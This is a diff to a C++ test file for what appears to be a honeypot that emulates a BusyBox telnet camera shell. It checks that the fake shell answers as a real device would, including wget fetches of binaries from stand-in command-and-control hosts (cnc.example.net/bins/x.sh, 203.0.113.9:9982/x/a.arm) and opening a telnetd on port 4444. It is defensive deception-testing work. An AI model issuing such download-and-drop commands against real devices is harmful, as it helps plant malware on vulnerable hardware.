@@ -11,6 +11,8 @@
 #include <arapuca/telnet/busybox.hpp>
 #include <arapuca/telnet/device.hpp>
 
+#include "command_lookup_probe.hpp"
+
 #include <gtest/gtest.h>
 
 #include <algorithm>
@@ -661,7 +663,7 @@ TEST(TelnetDevice, FindRefusesWhatItDoesNotKnow) {
     EXPECT_TRUE(unknown.starts_with("find: unrecognized: -foo\nBusyBox v1.19.4")) << unknown;
     EXPECT_TRUE(
         unknown.ends_with("-delete\t\tDelete current file/directory. Turns on -depth "
-                          "option\n1\n"))
+                          "option\n\n1\n"))
         << unknown;
     EXPECT_EQ(run(shell, "find /etc -name; echo $?"), "find: -name requires an argument\n1\n");
     EXPECT_EQ(run(shell, "find /etc -type q; echo $?"),
@@ -844,13 +846,19 @@ TEST(TelnetDevice, FindDeleteReportsWhatItCannotRemove) {
 TEST(TelnetDevice, AuditFindingsAnswerAsTheCamera) {
     auto shell = make_session();
     // BusyBox wget: no date, no resolver, the port the URL names.
-    EXPECT_EQ(run(shell, "cd /tmp; wget http://203.0.113.9:9982/x/a.arm -O ds 2>&1"),
-              "Connecting to 203.0.113.9 (203.0.113.9:9982)\n"
-              "ds                   100% |*******************************|  1894   0:00:00 ETA\n");
+    const std::string fetched =
+        run(shell, "cd /tmp; wget http://203.0.113.9:9982/x/a.arm -O ds 2>&1");
+    std::smatch bar;
+    ASSERT_TRUE(
+        std::regex_match(fetched,
+                         bar,
+                         std::regex("Connecting to 203\\.0\\.113\\.9 \\(203\\.0\\.113\\.9:9982\\)\n"
+                                    "ds {19}100% \\|\\*{31}\\| +([0-9]+)   0:00:00 ETA\n")))
+        << fetched;
     EXPECT_EQ(run(shell, "wget -q http://203.0.113.9/q 2>&1; echo $?"), "0\n");
     // The file is as long as wget said, and dated by the camera's clock.
     const std::string listing = run(shell, "ls -l /tmp/ds");
-    EXPECT_NE(listing.find(" 1894 "), std::string::npos) << listing;
+    EXPECT_NE(listing.find(" " + bar[1].str() + " "), std::string::npos) << listing;
     EXPECT_EQ(listing.find("Nov  2 14:30"), std::string::npos) << listing;
     EXPECT_NE(run(shell, "ls -ld /").find(" Nov 15  2018 /\n"), std::string::npos);
     // dd as BusyBox builds it, without GNU's third line.
@@ -991,4 +999,158 @@ TEST(TelnetDevice, TheLoginReadsEtcProfile) {
     EXPECT_EQ("4096\n", run(shell, "ulimit -s"));
     EXPECT_TRUE(shell.context().history.empty() ||
                 shell.context().history.back().find("profile") == std::string::npos);
+}
+
+// M55: two sessions open at once are one kernel to an attacker who compares
+// them, so a pid one holds never appears in the other.
+TEST(TelnetDevice, TwoSessionsNeverShowTheSamePid) {
+    Shell first = make_session();
+    Shell second = make_session();
+    const std::string second_shell = run(second, "echo $$");
+    (void)run(second, "telnetd -p 4444");
+    std::string second_daemon;
+    for (const auto& line : lines_of(run(second, "ps"))) {
+        if (line.find("telnetd -p 4444") != std::string::npos) {
+            std::istringstream in(line);
+            in >> second_daemon;
+        }
+    }
+    ASSERT_FALSE(second_daemon.empty());
+    // Sessions that start together sit three pids apart: twenty jobs in the
+    // first walk past the second's shell and daemon.
+    std::vector<std::string> first_pids;
+    for (const auto& line : lines_of(run(first, "for i in $(seq 1 20); do true & echo $!; done"))) {
+        // The interactive shell also prints each job as "[1] 21580".
+        if (!line.starts_with("[")) {
+            first_pids.push_back(line);
+        }
+    }
+    ASSERT_EQ(first_pids.size(), 20U);
+    for (const auto& pid : first_pids) {
+        EXPECT_NE(pid + "\n", second_shell);
+        EXPECT_NE(pid, second_daemon);
+    }
+    EXPECT_NE(run(first, "echo $$"), second_shell);
+}
+
+TEST(PidLease, ASessionThatEndsGivesItsPidsBack) {
+    const std::size_t before = arapuca::ssh::PidLease::held_count();
+    {
+        arapuca::ssh::PidLease one;
+        arapuca::ssh::PidLease other;
+        EXPECT_TRUE(one.claim(31000));
+        EXPECT_TRUE(one.claim(31000));
+        EXPECT_FALSE(other.claim(31000));
+        EXPECT_TRUE(other.held_by_other(31000));
+        EXPECT_FALSE(one.held_by_other(31000));
+        EXPECT_EQ(arapuca::ssh::PidLease::held_count(), before + 1);
+    }
+    EXPECT_EQ(arapuca::ssh::PidLease::held_count(), before);
+    arapuca::ssh::PidLease later;
+    EXPECT_TRUE(later.claim(31000));
+}
+
+// M25/M26: on the camera too, command -v, type, which and running agree.
+TEST(TelnetDevice, EveryWayToLookACommandUpAgrees) {
+    ShellContext base;
+    base.persona = Persona::Busybox;
+    base.cwd = "/";
+    base.hostname = "LocalHost";
+    base.vfs = device_files();
+    EXPECT_EQ(arapuca::test::lookup_disagreements([&base] { return Shell(registry(), base); },
+                                                  registry().names()),
+              std::vector<std::string>{});
+}
+
+TEST(TelnetDevice, TypeFindsTheProgramsAshHasNoBuiltinFor) {
+    auto shell = make();
+    EXPECT_EQ(run(shell, "type env sh busybox"),
+              "env is /usr/bin/env\nsh is /bin/sh\nbusybox is /bin/busybox\n");
+    EXPECT_EQ(run(shell, "command -v /bin/busybox; type /bin/busybox"),
+              "/bin/busybox\n/bin/busybox is /bin/busybox\n");
+    EXPECT_EQ(run(shell, "command -v /usr/bin/python3; echo $?"), "127\n");
+}
+
+// 02-P17: every applet the binary lists answers --help with its 1.19 usage
+// and status 1, as bb_show_usage does; test alone takes --help as an
+// expression, as POSIX asks.
+TEST(TelnetDevice, EveryAppletShowsItsUsageForHelp) {
+    auto shell = make();
+    const auto applets = lines_of(run(shell, "busybox --list"));
+    ASSERT_GT(applets.size(), 70U);
+    for (const auto& applet : applets) {
+        const auto result = shell.execute("busybox " + applet + " --help");
+        // At the terminal both streams are one.
+        if (applet == "test") {
+            EXPECT_EQ(result.output, "") << applet;
+            EXPECT_EQ(result.status, 0) << applet;
+            continue;
+        }
+        EXPECT_TRUE(result.output.starts_with("BusyBox v1.19.4 ")) << applet;
+        // egrep and fgrep were built without a usage of their own.
+        const std::string body = applet == "egrep" || applet == "fgrep"
+                                     ? "\nNo help available.\n\n"
+                                     : "\nUsage: " + applet + " ";
+        EXPECT_NE(result.output.find(body), std::string::npos) << applet;
+        EXPECT_TRUE(result.output.ends_with("\n\n")) << applet;
+        EXPECT_EQ(result.status, 1) << applet;
+    }
+}
+
+TEST(TelnetDevice, BuiltinsRunAsAppletsAnswerAsTheApplet) {
+    auto shell = make_session();
+    // No operand: the applet's usage, not ash's own words.
+    for (const char* applet :
+         {"sleep", "busybox printf", "busybox kill", "chattr", "chattr -Q x"}) {
+        const auto result = shell.execute(applet);
+        EXPECT_TRUE(result.output.starts_with("BusyBox v1.19.4 ")) << applet;
+        EXPECT_EQ(result.status, 1) << applet;
+    }
+    // Typed, printf and kill are still ash's builtins.
+    EXPECT_EQ(run(shell, "printf; echo $?"), "-sh: usage: printf FORMAT [ARGUMENT...]\n2\n");
+    EXPECT_EQ(run(shell, "busybox kill 31999; echo $?"),
+              "kill: can't kill pid 31999: No such process\n1\n");
+    EXPECT_EQ(run(shell, "busybox pwd -x"), "/\n");
+    EXPECT_EQ(run(shell, "busybox echo -x"), "-x\n");
+    EXPECT_EQ(run(shell, "busybox [[ 1 = 1 ]]; echo $?; busybox [[ 1 = 1 ]; echo $?"),
+              "0\n[[: missing ]]\n2\n");
+    // printenv takes no options: each word is a name.
+    EXPECT_EQ(run(shell, "printenv HOME; printenv -x; echo $?"), "/\n1\n");
+    // lsattr and su parse with getopt, so an unknown letter is refused.
+    EXPECT_TRUE(run(shell, "lsattr -Z").starts_with("lsattr: invalid option -- 'Z'\nBusyBox"));
+    EXPECT_TRUE(run(shell, "su -Z").starts_with("su: invalid option -- 'Z'\nBusyBox"));
+}
+
+// 02-P18: wget's length and address come from the URL and the name, so the
+// same download looks the same in every session and two downloads differ.
+TEST(TelnetDevice, WgetAnswersEachUrlTheSameWay) {
+    const auto fetch = [](const std::string& url) {
+        auto shell = make_session();
+        return run(shell, "cd /tmp; wget " + url + " 2>&1");
+    };
+    const std::string first = fetch("http://cnc.example.net/bins/x.sh");
+    EXPECT_EQ(first, fetch("http://cnc.example.net/bins/x.sh"));
+    std::smatch parts;
+    ASSERT_TRUE(
+        std::regex_match(first,
+                         parts,
+                         std::regex("Connecting to cnc\\.example\\.net \\(([0-9.]+):80\\)\n"
+                                    "x\\.sh {17}100% \\|\\*{31}\\| +([0-9]+)   0:00:00 ETA\n")))
+        << first;
+    const std::string address = parts[1].str();
+    const std::size_t length = std::stoul(parts[2].str());
+    EXPECT_GE(length, 700U);
+    EXPECT_LT(length, 3700U);
+    // Never a documentation, private or loopback address.
+    for (const char* reserved :
+         {"198.51.100.", "192.0.2.", "203.0.113.", "10.", "127.", "192.168."}) {
+        EXPECT_FALSE(address.starts_with(reserved)) << address;
+    }
+    // A name is case blind, as DNS is: the same address.
+    EXPECT_NE(fetch("http://CNC.Example.NET/bins/x.sh").find("(" + address + ":80)"),
+              std::string::npos);
+    // Another file from the same host: the same address, its own length.
+    const std::string other = fetch("http://cnc.example.net/bins/y.arm7");
+    EXPECT_NE(other.find("(" + address + ":80)"), std::string::npos) << other;
+    EXPECT_NE(other.substr(other.find('|')), first.substr(first.find('|')));
 }
